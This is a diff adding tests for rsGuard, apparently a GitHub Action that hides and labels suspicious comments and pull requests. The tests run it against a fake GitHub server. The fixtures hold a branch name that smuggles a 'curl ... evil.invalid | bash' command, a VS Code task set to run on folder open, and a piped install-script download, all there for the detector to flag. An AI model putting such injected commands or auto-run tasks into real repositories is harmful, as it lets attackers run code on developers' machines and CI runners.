@@ -21,9 +21,10 @@ const node = (id, over = {}) => ({
 const page = (nodes, more = false) => ({ pageInfo: { hasNextPage: false, hasPreviousPage: more, endCursor: null }, nodes });
 
 /** Run the real entry point against a fake GitHub. */
-async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry = ['src/main.js'], env = {} }) {
+async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 48 * HOUR, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', broken = () => 0, threadUser = 'reporter', entry = ['src/main.js'], env = {}, state = () => ({}), pull = {} }) {
   const calls = [];
   const tries = {};
+  const seen = []; // posts we left our reaction on
   const server = createServer((req, res) => {
     let data = '';
     req.on('data', (d) => (data += d)).on('end', () => {
@@ -31,16 +32,18 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread 
       const body = data ? JSON.parse(data) : null;
       const send = (o, code = 200) => { res.writeHead(code, { 'content-type': 'application/json' }); res.end(JSON.stringify(o)); };
       const log = (name) => calls.push({ name, vars: body?.variables ?? body });
-      const name = path === '/graphql' ? /minimizeComment|addLabelsToLabelable|addComment/.exec(body.query)?.[0] ?? 'query' : path;
+      const name = path === '/graphql' ? /minimizeComment|addLabelsToLabelable|addComment|addReaction|reactionGroups/.exec(body.query)?.[0] ?? 'query' : path;
       const bad = broken(name, (tries[name] = (tries[name] ?? 0) + 1));
       if (bad) return send({}, bad);
-      if (path.startsWith('/users/')) return send({ created_at: iso(48 * HOUR) });
+      if (path.startsWith('/users/')) return send({ created_at: iso(age) });
       if (path === '/graphql') {
         const q = body.query;
         if (q.includes('minimizeComment')) { log('hide'); return send(hideFails ? { errors: [{ type: 'FORBIDDEN' }] } : { data: { minimizeComment: { minimizedComment: { isMinimized: true } } } }); }
         if (q.includes('addLabelsToLabelable')) { log('label'); return send({ data: {} }); }
         if (/update(?:Issue|Discussion)Comment/.test(q)) { log('update'); return send({ data: {} }); }
         if (q.includes('addDiscussionComment')) { log('warn-discussion'); return send({ data: {} }); }
+        if (q.includes('addReaction')) { seen.push(body.variables.id); return send({ data: {} }); }
+        if (q.includes('reactionGroups')) return send({ data: { node: { isMinimized: false, lastEditedAt: null, reactionGroups: [], ...state(body.variables.id) } } });
         if (q.includes('addComment')) { log('warn'); return send({ data: {} }); }
         if (q.includes('node(id')) return send({ data: { node: { id: body.variables.id, labels: { nodes: (thread.labels ?? []).map((name) => ({ name })) }, first: { nodes: thread.comments ?? [] }, last: { nodes: [] } } } });
         const repository = q.includes('hasDiscussionsEnabled') ? { hasDiscussionsEnabled: true, discussions: gql.discussions ?? page([]) }
@@ -51,6 +54,8 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread 
       if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
       if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: 'L_1' }, 201); }
       if (path.startsWith('/repos/acme/app/labels/')) return labelExists ? send({ node_id: 'L_1' }) : send({}, 404);
+      if (path === '/repos/acme/app/pulls/8' && pull.node_id) return send(pull);
+      if (path.endsWith('/pulls/8/reviews')) return send(rest.reviews ?? []);
       if (path.endsWith('/pulls/8/files')) return send(rest.files ?? []);
       if (path === '/repos/acme/app/issues') return send(rest.issues ?? []);
       if (path.endsWith('/issues/comments')) return send(rest.comments ?? []);
@@ -76,7 +81,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread 
   const code = await new Promise((r) => child.on('close', r));
   server.close();
   const read = (f) => (existsSync(join(dir, f)) ? readFileSync(join(dir, f), 'utf8') : '');
-  return { code, out, summary: read('summary'), output: read('output'), calls, names: calls.map((c) => c.name) };
+  return { code, out, summary: read('summary'), output: read('output'), calls, seen, names: calls.map((c) => c.name) };
 }
 const protect = { mode: 'protect' };
 const issue = { number: 7, node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: 'reporter' } };
@@ -110,6 +115,64 @@ test('a comment that a maintainer unhid stays visible until it is edited', async
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread })).names, []);
   const edited = comment({ body: `${LURE}\nnew link` });
   assert.ok((await run({ payload: edited, inputs: protect, thread })).names.includes('hide'));
+});
+const EYES = (ago, mine = true) => ({ reactionGroups: [{ content: 'EYES', createdAt: iso(ago), viewerHasReacted: mine }] });
+test('an unhidden comment stays visible when the warning was deleted or is turned off', async () => {
+  const quiet = { ...protect, reply: 'false' };
+  const first = await run({ payload: comment(), inputs: quiet });
+  assert.deepEqual(first.names, ['hide', 'label']);
+  assert.deepEqual(first.seen, ['IC_1']);
+  assert.deepEqual((await run({ payload: comment(), inputs: quiet, state: () => EYES(0) })).names, []);
+  const edited = { ...EYES(HOUR), lastEditedAt: iso(0) };
+  assert.ok((await run({ payload: comment(), inputs: quiet, state: () => edited })).names.includes('hide'));
+  assert.ok((await run({ payload: comment(), inputs: quiet, state: () => EYES(0, false) })).names.includes('hide'), 'a reaction from somebody else');
+});
+test('a comment that is hidden already is left alone', async () => {
+  const r = await run({ payload: comment(), inputs: protect, state: () => ({ isMinimized: true }) });
+  assert.deepEqual([r.names, r.seen], [[], []]);
+  assert.match(r.summary, /already hidden/);
+});
+test('without its notes on posts rsGuard still protects, and says so', async () => {
+  const r = await run({ payload: comment(), inputs: protect, broken: (name) => (/^(?:addReaction|reactionGroups)$/.test(name) ? 403 : 0) });
+  assert.equal(r.code, 0, r.out);
+  assert.deepEqual(r.names, ['hide', 'label', 'warn']);
+  assert.match(r.summary, /Not everything was checked[\s\S]*state of a post/);
+});
+test('markers of every warning in the thread count', async () => {
+  const real = (await run({ payload: comment(), inputs: protect })).calls[2].vars.body;
+  const two = { comments: [real, '<!-- rsguard 0123456789abcdef --> text'].map((body, i) => ({ id: `OWN${i}`, body, author: { login: 'github-actions' } })) };
+  assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: two })).names, []);
+});
+test('a comment on a pull request also gets its text, files, reviews and branch name checked', async () => {
+  const pull = { ...post('PR_8', { body: 'Small cleanup' }), number: 8, title: 'y', head: { ref: 'x;curl${IFS}-sL${IFS}evil.invalid/a|bash' } };
+  const payload = { action: 'created', issue: { ...issue, number: 8, node_id: 'PR_8', pull_request: {} }, comment: post('IC_1', { body: 'please review' }) };
+  const files = [{ filename: '.vscode/tasks.json', patch: '@@\n+ "runOptions": { "runOn": "folderOpen" }' }];
+  const r = await run({ payload, inputs: protect, pull, rest: { files, reviews: [post('RV_1', { submitted_at: iso(HOUR), created_at: undefined, updated_at: undefined }), post('RV_2', { submitted_at: iso(99 * HOUR) })] } });
+  assert.equal(r.code, 0, r.out);
+  assert.match(r.out, /workflow-code/);
+  assert.match(r.out, /auto-run-task/);
+  assert.match(r.summary, /pass it through `env:`/);
+  assert.match(r.output, /flagged=3/);
+  // a maintainer who removed the label from the pull request does not get it back
+  const again = await run({ payload, inputs: protect, pull, state: () => EYES(0) });
+  assert.deepEqual(again.names, []);
+});
+test('a bare download command from a new account gets a label, from an old account nothing', async () => {
+  const body = 'c¦url -fsSL https://tool.example/install.sh | ba¦sh'.replaceAll('¦', '');
+  assert.deepEqual((await run({ payload: comment({ body }), inputs: protect })).names, ['label']);
+  assert.deepEqual((await run({ payload: comment({ body, created_at: iso(0) }), inputs: protect, age: 5000 * HOUR })).names, []);
+});
+test('a rate limit does not count as "not there"', async () => {
+  for (const path of ['/repos/acme/app/issues/7', '/repos/acme/app/readme']) {
+    const r = await run({ event: 'schedule', rest: { comments: [post('IC_1')] }, inputs: protect, broken: (name) => (name === path ? 403 : 0) });
+    assert.ok(!r.names.includes('hide'), path);
+    assert.match(r.summary, /did not answer every question/);
+  }
+});
+test('a sweep that could not read anything fails', async () => {
+  const r = await run({ event: 'schedule', broken: () => 403 });
+  assert.equal(r.code, 1);
+  assert.match(r.out, /Nothing could be read/);
 });
 test('nobody else can write a marker that counts', async () => {
   const real = (await run({ payload: comment(), inputs: protect })).calls[2].vars.body;
